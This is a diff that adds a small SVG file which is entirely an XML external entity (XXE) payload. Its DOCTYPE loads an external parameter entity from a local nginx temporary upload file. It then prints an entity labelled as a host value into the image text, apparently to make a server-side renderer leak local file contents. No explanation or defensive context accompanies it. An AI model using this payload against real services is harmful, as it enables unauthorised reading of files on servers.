@@ -1,0 +1,9 @@
+<?xml version="1.0"?>
+<!DOCTYPE svg [
+<!ENTITY % ext SYSTEM "file:///opt/bitnami/nginx/client_body_temp/0000000015">
+%ext;
+]>
+<svg xmlns="http://www.w3.org/2000/svg" width="2000" height="140">
+<rect width="2000" height="140" fill="white"/>
+<text x="6" y="50" font-size="24" font-family="monospace" fill="black">NF 15 HOST: &d0;</text>
+</svg>
